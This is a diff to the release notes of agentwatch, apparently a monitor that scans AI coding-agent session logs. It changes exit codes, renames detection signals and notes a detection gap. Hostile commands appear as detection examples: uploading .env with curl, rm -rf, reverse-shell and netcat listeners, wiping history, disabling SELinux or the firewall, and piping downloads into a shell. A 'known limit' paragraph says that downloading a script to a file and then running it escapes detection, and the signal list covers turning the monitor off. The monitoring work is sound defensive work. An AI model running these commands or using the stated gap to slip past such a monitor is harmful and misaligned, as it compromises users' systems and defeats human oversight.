@@ -30,7 +30,10 @@ For anyone who runs agentwatch in CI or reads its JSON. Each line was checked by
 | ... a `.env` or key file uploaded with `curl -d @file`, or read just before a web fetch | 1 | 2 |
 | ... Codex ran `sudo rm -rf` or `cat .env` through `exec_command` | 0 | 1 |
 | ... Codex uploaded a `.env` file through `exec_command` | 0 | 2 |
-| ... an ordinary `chmod 755` in the project, `rm -rf /tmp/<name>`, a localhost poll, an edit to `secret_scanner.py`, an example key | 2 | 0 |
+| ... `~/.ssh/authorized_keys` or `.env` written with the Write tool | 2 | 1 |
+| ... an ordinary `chmod 755` in the project, `rm -rf /tmp/<name>`, an edit to `secret_scanner.py`, an example key | 2 | 0 |
+| ... the same `chmod 755` or `rm -rf /tmp/<name>` sent as `bash -lc "..."` through Codex's older `shell` tool | 2 | 1 |
+| ... `sleep 1; curl localhost:3000/health` in a session of 10 or more actions (0 on both in a shorter one) | 2 | 0 |
 | `check --security` with a health score of 40 to 59 | 0 | 1 |
 | `check --security` with a health score below 40 | 0 | 2 |
 | `--siem-log` or `--audit-log` file that can't be written | 1 (traceback) | 2 |
@@ -40,6 +43,22 @@ For anyone who runs agentwatch in CI or reads its JSON. Each line was checked by
 If your gate fails on any non-zero code, it still fails for `sudo rm -rf`. If it fails
 only on **2**, that command no longer trips it: test for 1 as well. If it treats **1** as
 a warning, handle 3 (nothing was scanned) separately.
+
+**Signal names** (the `signal` field in `--json` and `--siem-log`). Update any gate or SIEM
+rule that filters on them:
+
+- `dangerous_command` was split. These are now `takeover_command`, still critical and still
+  exit 2: reverse shells, `nc`, `ncat` and `socat` listeners, wiping the shell history
+  (`history -c`, `~/.bash_history`), and turning off SELinux or the firewall (`setenforce 0`,
+  `iptables -F`, `ufw disable`). A rule on `dangerous_command` must add `takeover_command`,
+  or it misses them.
+- `dangerous_command` keeps the destructive commands (`rm -rf`, also of `/var/log`, `mkfs`,
+  `dd` onto a disk). On their own they now exit 1.
+- New: `remote_script` (a download or decoded text piped into a shell), `monitor_tamper`
+  (`agentwatch guard off` and similar) and the health signal `test_tampering`. 0.2.1 reported
+  nothing for these.
+- No other signal was renamed, and none was removed. `credential_access` and
+  `credential_exfil` keep their names but now also cover shell commands.
 
 **Verdicts and scores**
 
@@ -101,6 +120,12 @@ still flagged (our own judgement, 5 sessions).
 
 For large logs, install the extra: `pipx install "agentwatch-monitor[re2]"`.
 
+**Known limit**: a script that is downloaded to a file and then run is not reported, in one
+command or in several: `curl -o x URL && chmod +x x && ./x`, or `wget URL/i.sh && bash i.sh`,
+scans as secure (#333). 0.2.1 missed these too, except that it called any `chmod 755`
+compromised. Only a download fed straight to a shell (`curl ... | sh`,
+`bash <(curl ...)`) is reported.
+
 ### Highlights
 
 - **See more**: `agentwatch visual` (a local browser page), `subagents`, `tools`, `ledger`
@@ -110,13 +135,14 @@ For large logs, install the extra: `pipx install "agentwatch-monitor[re2]"`.
   `rm -rf ~`, `git push --force` or a secrets read, spend caps (`agentwatch budget`), and
   alerts when a session needs you or has finished.
 - **Check more**: `config-scan` for agent configs, MCP servers and skills; tests made to
-  pass by skipping them; credentials read or uploaded by shell commands; commands that
-  download and run code.
+  pass by skipping them; credentials read or uploaded by shell commands; downloads
+  piped straight into a shell (`curl ... | sh`).
 - **Fewer sessions called "compromised"**: 1 of 22 logs from one user, where 0.2.1 said 11.
   Most of the others are now at risk instead, 11 of the 17 sessions are still flagged, and
   these logs were used to tune 0.3.0. See "On real sessions" above.
-- **Hardened**: hostile log lines can no longer stall a scan, control characters from a
-  log no longer reach your terminal, and logs with wrong value types no longer crash it.
+- **Hardened**: crafted log lines that kept 0.2.1 busy for minutes now take seconds (a 1 MB
+  command can still take 5 to 20 seconds of CPU time without the `re2` extra, about 2 with
+  it), control characters from a log no longer reach your terminal, and logs with wrong value types no longer crash it.
 
 ### Added
 
@@ -826,7 +852,8 @@ For large logs, install the extra: `pipx install "agentwatch-monitor[re2]"`.
   (`pipx install "agentwatch-monitor[re2]"`; wheels for CPython 3.11-3.14 on Windows,
   macOS 13+ and Linux x86_64/aarch64), with Python's own matching rules kept (Unicode
   classes, case folding, spans); otherwise, and for the few patterns RE2 cannot take,
-  Python's `re` in overlapping windows, so no input can stall a scan. Before, 100 KB of
+  Python's `re` in overlapping windows, so the time grows with the length of the input and
+  no longer explodes. Before, 100 KB of
   crafted text took over 60 s in the dangerous-command detector, 35 s in the C2-beacon
   detector and 3 s in the sensitive-path check. With RE2, findings are identical to
   before (checked against the old patterns over every test fixture and a fuzzed
@@ -834,7 +861,7 @@ For large logs, install the extra: `pipx install "agentwatch-monitor[re2]"`.
   sensitive paths, dangerous and takeover commands, the C2 beacon, malicious skills,
   DNS exfiltration, the JWT in secret output) run as one attempt per line or run of
   key characters: exact at any length, and at most about 0.6 s per MB of crafted
-  input; the rest run in windows and are identical except for a match longer than the
+  input for each such pattern (a whole scan runs many: see "Hardened" above); the rest run in windows and are identical except for a match longer than the
   window (64 chars for the other skill patterns, 256 for DNS, 512 for paths, 4,096 or
   more for the rest, e.g. a JWT over ~70 KB). Sprint 50's patterns (takeover commands, example-key and local-default checks)
   are covered too. `pip install "agentwatch-monitor[re2]"` is recommended.
